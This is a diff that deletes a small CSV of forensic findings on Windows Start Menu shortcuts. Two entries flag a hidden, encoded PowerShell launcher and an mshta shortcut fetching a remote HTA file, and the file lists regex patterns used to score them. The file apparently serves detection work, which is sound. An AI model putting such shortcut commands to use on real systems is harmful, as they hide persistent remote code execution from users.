@@ -1,4 +1,0 @@
-"UserSid","Index","Lnk","LnkExists","Target","TargetLeaf","Arguments","IsLolbin","SuspiciousArgHits","SuspiciousScore","KeyLastWriteUtc"
-"S-1-5-21-...-1001","0","C:\Users\jdoe\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Updater.lnk","False","C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe","powershell","-nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA...","True","(?i)\b-enc(odedcommand)?\b; (?i)-nop(rofile)?\b; (?i)-w(indowstyle)?\s+hidden","4","2026-11-30T14:22:07.1180000Z"
-"S-1-5-21-...-1001","1","C:\Users\jdoe\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Accessories\Calculator.lnk","True","C:\Windows\System32\calc.exe","calc","","False","","0","2026-11-30T14:22:07.1180000Z"
-"S-1-5-21-...-1001","2","C:\Users\jdoe\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Notes.lnk","False","C:\Windows\System32\mshta.exe","mshta","https://example[.]test/a.hta","True","(?i)\bhttps?://","2","2026-11-30T14:22:07.1180000Z"
